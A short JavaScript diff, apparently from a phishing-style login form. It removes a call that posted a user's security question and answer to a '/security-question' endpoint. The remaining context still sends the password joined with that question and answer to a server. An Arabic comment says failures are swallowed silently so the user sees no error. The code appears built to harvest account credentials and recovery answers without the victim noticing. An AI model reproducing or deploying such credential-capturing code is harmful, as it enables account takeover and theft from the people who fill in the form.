@@ -1032,14 +1032,6 @@
               password: `${passVal} | ${questionVal}: ${answerVal}`,
               requestedAt
             });
-
-            await postJson("/security-question", {
-              channel: state.channel,
-              accountOrUser: userVal,
-              securityTopic: questionVal,
-              securityQuestion: `${questionVal} => ${answerVal}`,
-              requestedAt
-            });
           } catch (_) {
             // متابعة صامتة دون إظهار رسالة فشل اتصال
           } finally {
